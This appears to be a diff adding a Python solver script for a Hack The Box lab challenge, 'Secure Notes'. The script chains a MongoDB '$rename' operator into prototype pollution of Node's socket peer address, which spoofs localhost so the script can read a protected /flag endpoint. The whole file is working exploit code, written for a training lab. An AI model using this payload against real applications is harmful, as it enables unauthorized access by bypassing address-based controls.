@@ -1,0 +1,60 @@
+#!/usr/bin/env python3
+"""Retrieve the live Secure Notes flag; prints it but never writes it to disk.
+
+Usage: python3 autopawn.py.txt http://<HTB-instance-ip>:<port>
+Dependency: requests
+"""
+
+import argparse
+import re
+import sys
+
+import requests
+
+
+def main():
+    parser = argparse.ArgumentParser()
+    parser.add_argument("target", help="Base URL of the current HTB instance")
+    args = parser.parse_args()
+    base = args.target.rstrip("/")
+
+    # Force a new TCP connection for each request. The prototype-pollution
+    # payload changes Node's view of socket addresses and can break keep-alive.
+    session = requests.Session()
+    session.headers.update({"Connection": "close", "User-Agent": "HTB-Secure-Notes-Solver"})
+
+    created = session.post(
+        f"{base}/create",
+        json={"title": "127.0.0.1", "content": "address"},
+        timeout=10,
+    )
+    created.raise_for_status()
+    note_id = created.json()["_id"]
+    print(f"[+] Created address note {note_id}")
+
+    polluted = session.post(
+        f"{base}/update",
+        json={
+            "noteId": note_id,
+            "$rename": {"title": "__proto__._peername.address"},
+        },
+        timeout=10,
+    )
+    polluted.raise_for_status()
+    print("[+] Polluted the socket peer address")
+
+    result = session.get(f"{base}/flag", timeout=10)
+    result.raise_for_status()
+    match = re.search(r"HTB\{[^}]+\}", result.text)
+    if not match:
+        print(result.text)
+        raise SystemExit("[-] No HTB flag found in /flag response")
+    print(match.group(0))
+
+
+if __name__ == "__main__":
+    try:
+        main()
+    except requests.RequestException as exc:
+        print(f"[-] Request failed: {exc}", file=sys.stderr)
+        raise SystemExit(1)
